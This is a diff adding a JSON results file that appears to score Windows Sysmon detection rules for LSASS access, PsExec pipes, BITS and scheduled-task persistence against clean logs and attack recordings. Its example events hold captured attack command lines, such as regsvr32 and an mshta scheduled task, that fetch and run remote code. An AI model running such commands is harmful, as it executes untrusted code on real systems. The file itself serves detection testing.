@@ -1,0 +1,331 @@
+{
+  "clean": {
+    "machines": {
+      "win10-client": {
+        "events": 784156,
+        "split": "tuning",
+        "unreadable": 0
+      },
+      "win11-client": {
+        "events": 1758102,
+        "split": "unseen",
+        "unreadable": 1
+      },
+      "win11-client-2023": {
+        "events": 1794003,
+        "split": "unseen",
+        "unreadable": 0
+      },
+      "win2022-0-20348-azure": {
+        "events": 1450883,
+        "split": "unseen",
+        "unreadable": 0
+      },
+      "win2022-ad": {
+        "events": 451934,
+        "split": "tuning",
+        "unreadable": 0
+      },
+      "win2022-evtx": {
+        "events": 242133,
+        "split": "tuning",
+        "unreadable": 0
+      },
+      "win7-x86": {
+        "events": 130028,
+        "split": "unseen",
+        "unreadable": 0
+      }
+    },
+    "rules": {
+      "bits-job-persistence": {
+        "win10-client": {
+          "alerts": 0,
+          "draft_alerts": 60,
+          "eligible": 2215,
+          "sources": {}
+        },
+        "win11-client": {
+          "alerts": 0,
+          "draft_alerts": 144,
+          "eligible": 2246,
+          "sources": {}
+        },
+        "win11-client-2023": {
+          "alerts": 0,
+          "draft_alerts": 140,
+          "eligible": 2323,
+          "sources": {}
+        },
+        "win2022-0-20348-azure": {
+          "alerts": 0,
+          "draft_alerts": 49,
+          "eligible": 2617,
+          "sources": {}
+        },
+        "win2022-ad": {
+          "alerts": 0,
+          "draft_alerts": 104,
+          "eligible": 3759,
+          "sources": {}
+        },
+        "win2022-evtx": {
+          "alerts": 0,
+          "draft_alerts": 22,
+          "eligible": 1274,
+          "sources": {}
+        },
+        "win7-x86": {
+          "alerts": 0,
+          "draft_alerts": 28,
+          "eligible": 659,
+          "sources": {}
+        }
+      },
+      "lsass-memory-access-v2": {
+        "win10-client": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 34266,
+          "sources": {}
+        },
+        "win11-client": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 60746,
+          "sources": {}
+        },
+        "win11-client-2023": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 593139,
+          "sources": {}
+        },
+        "win2022-0-20348-azure": {
+          "alerts": 2,
+          "draft_alerts": 0,
+          "eligible": 891691,
+          "sources": {
+            "C:\\Users\\neo\\Downloads\\procexp64.exe": 2
+          }
+        },
+        "win2022-ad": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 27183,
+          "sources": {}
+        },
+        "win2022-evtx": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 6127,
+          "sources": {}
+        },
+        "win7-x86": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 6211,
+          "sources": {}
+        }
+      },
+      "psexec-named-pipe": {
+        "win10-client": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 4736,
+          "sources": {}
+        },
+        "win11-client": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 7051,
+          "sources": {}
+        },
+        "win11-client-2023": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 23956,
+          "sources": {}
+        },
+        "win2022-0-20348-azure": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 4915,
+          "sources": {}
+        },
+        "win2022-ad": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 7120,
+          "sources": {}
+        },
+        "win2022-evtx": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 2284,
+          "sources": {}
+        },
+        "win7-x86": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 0,
+          "sources": {}
+        }
+      },
+      "scheduled-task-creation": {
+        "win10-client": {
+          "alerts": 1,
+          "draft_alerts": 11,
+          "eligible": 2215,
+          "sources": {
+            "C:\\Users\\user\\AppData\\Local\\Temp\\is-GLVF6.tmp\\target.tmp": 1
+          }
+        },
+        "win11-client": {
+          "alerts": 0,
+          "draft_alerts": 9,
+          "eligible": 2246,
+          "sources": {}
+        },
+        "win11-client-2023": {
+          "alerts": 5,
+          "draft_alerts": 11,
+          "eligible": 2323,
+          "sources": {
+            "C:\\ProgramData\\Avira\\Launcher\\Temp\\deployment72f00b86-91de-4589-8567-e75b35a7f433\\03760df1-bcb4-4d15-a63c-e5d4c1542376\\avira_____laun-finalmigration-alpha.exe": 1,
+            "C:\\Windows\\Temp\\is-G92JK.tmp\\avira_spotlight_setup_laun.tmp": 4
+          }
+        },
+        "win2022-0-20348-azure": {
+          "alerts": 0,
+          "draft_alerts": 1,
+          "eligible": 2617,
+          "sources": {}
+        },
+        "win2022-ad": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 3759,
+          "sources": {}
+        },
+        "win2022-evtx": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 1274,
+          "sources": {}
+        },
+        "win7-x86": {
+          "alerts": 0,
+          "draft_alerts": 0,
+          "eligible": 659,
+          "sources": {}
+        }
+      }
+    }
+  },
+  "examples": {
+    "bits-job-persistence": {
+      "Channel": "Microsoft-Windows-Sysmon/Operational",
+      "CommandLine": "/u /s /i:https://raw.githubusercontent.com/3gstudent/SCTPersistence/master/calc.sct scrobj.dll",
+      "Computer": "IEWIN7",
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\regsvr32.exe",
+      "ParentCommandLine": "C:\\Windows\\system32\\svchost.exe -k netsvcs",
+      "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+      "RecordID": 17287,
+      "Time": "2019-05-13T18:03:19.6814780Z"
+    },
+    "lsass-memory-access-v2": {
+      "CallTrace": "C:\\Users\\administrator\\Desktop\\x64\\Outflank-Dumpert.exe+134da|C:\\Users\\administrator\\Desktop\\x64\\Outflank-Dumpert.exe+12e6d|C:\\Users\\administrator\\Desktop\\x64\\Outflank-Dumpert.exe+13f09|C:\\Users\\administrator\\Desktop\\x64\\Outflank-Dumpert.exe+13dae|C:\\Users\\administrator\\Desktop\\x64\\Outflank-Dumpert.exe+13c6e|C:\\Users\\administrator\\Desktop\\x64\\Outflank-Dumpert.exe+13f99|C:\\Windows\\system32\\KERNEL32.DLL+13d2|C:\\Windows\\SYSTEM32\\ntdll.dll+154f4",
+      "Channel": "Microsoft-Windows-Sysmon/Operational",
+      "Computer": "alice.insecurebank.local",
+      "EventID": 10,
+      "GrantedAccess": "0x1fffff",
+      "RecordID": 238374,
+      "SourceImage": "C:\\Users\\administrator\\Desktop\\x64\\Outflank-Dumpert.exe",
+      "TargetImage": "C:\\Windows\\system32\\lsass.exe",
+      "Time": "2019-06-21T07:35:37.3291855Z"
+    },
+    "psexec-named-pipe": {
+      "Channel": "Microsoft-Windows-Sysmon/Operational",
+      "Computer": "MSEDGEWIN10",
+      "EventID": 17,
+      "Image": "C:\\Windows\\svchost.exe",
+      "PipeName": "\\svchost-MSEDGEWIN10-8116-stdin",
+      "ProcessId": "1120",
+      "RecordID": 409647,
+      "Time": "2020-09-27T13:42:01.0926648Z"
+    },
+    "scheduled-task-creation": {
+      "Channel": "Microsoft-Windows-Sysmon/Operational",
+      "CommandLine": "\"C:\\Windows\\System32\\schtasks.exe\" /Create /sc MINUTE /MO 60 /TN MSOFFICE_ /TR \"mshta.exe https://hotelesms.com/Injection.txt\" /F ",
+      "Computer": "IEWIN7",
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+      "RecordID": 4129,
+      "Time": "2019-05-21T15:32:59.7698258Z",
+      "User": "IEWIN7\\IEUser"
+    }
+  },
+  "problems": [],
+  "recordings": 278,
+  "rules": {
+    "bits-job-persistence": {
+      "draft_missed_recordings": [],
+      "events": 5,
+      "other_matches": {},
+      "recordings": 3
+    },
+    "lsass-memory-access-v2": {
+      "draft_missed_recordings": [
+        "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx",
+        "Credential Access/CA_sysmon_hashdump_cmd_meterpreter.evtx",
+        "Credential Access/babyshark_mimikatz_powershell.evtx",
+        "Credential Access/ppl_bypass_ppldump_knowdll_hijack_sysmon_security.evtx",
+        "Credential Access/sysmon_10_11_lsass_memdump.evtx",
+        "Credential Access/sysmon_10_11_outlfank_dumpert_and_andrewspecial_memdump.evtx",
+        "Credential Access/sysmon_10_lsass_mimikatz_sekurlsa_logonpasswords.evtx",
+        "Credential Access/sysmon_3_10_Invoke-Mimikatz_hosted_Github.evtx",
+        "Discovery/discovery_meterpreter_ps_cmd_process_listing_sysmon_10.evtx"
+      ],
+      "events": 17,
+      "other_matches": {
+        "credential_access/host/empire_powerdump_sam_access.zip": 1,
+        "lateral_movement/host/covenant_psremoting_command.zip": 9,
+        "lateral_movement/host/covenant_wmi_wbemcomn_dll_hijack.zip": 1,
+        "lateral_movement/host/empire_dcom_shellwindows_stager.zip": 1,
+        "lateral_movement/host/empire_smbexec_dcerpc_smb_svcctl.zip": 1,
+        "persistence/host/empire_wmi_local_event_subscriptions_elevated_user.zip": 3
+      },
+      "recordings": 9
+    },
+    "psexec-named-pipe": {
+      "draft_missed_recordings": [
+        "Defense Evasion/DE_renamed_psexec_service_sysmon_17_18.evtx"
+      ],
+      "events": 9,
+      "other_matches": {},
+      "recordings": 2
+    },
+    "scheduled-task-creation": {
+      "draft_missed_recordings": [],
+      "events": 6,
+      "other_matches": {},
+      "recordings": 5
+    }
+  },
+  "titles": {
+    "credential_access/host/cmd_lsass_memory_dumpert_syscalls.zip": "Lsass Memory Dump via Syscalls",
+    "credential_access/host/cmd_psexec_lsa_secrets_dump.zip": "Psexec Reg LSA Secrets Dump",
+    "credential_access/host/empire_mimikatz_logonpasswords.zip": "Empire Mimikatz LogonPasswords",
+    "credential_access/host/empire_mimikatz_lsadump_patch.zip": "Empire Mimikatz Lsadump LSA Patch",
+    "credential_access/host/empire_over_pth_patch_lsass.zip": "Empire Over-Pass-The-Hash",
+    "credential_access/host/psh_lsass_memory_dump_comsvcs.zip": "Lsass Memory Dump via Comsvcs.dll",
+    "credential_access/host/rdp_interactive_taskmanager_lsass_dump.zip": "RDP TaskManager LSASS Dump",
+    "lateral_movement/host/schtask_create.zip": "Remote Scheduled Task Creation",
+    "lateral_movement/host/schtask_modification.zip": "Remote Scheduled Task Modification",
+    "persistence/host/empire_schtasks_creation_execution_elevated_user.zip": "Empire Elevated Scheduled Tasks",
+    "persistence/host/empire_schtasks_creation_standard_user.zip": "Empire Userland Scheduled Tasks"
+  }
+}
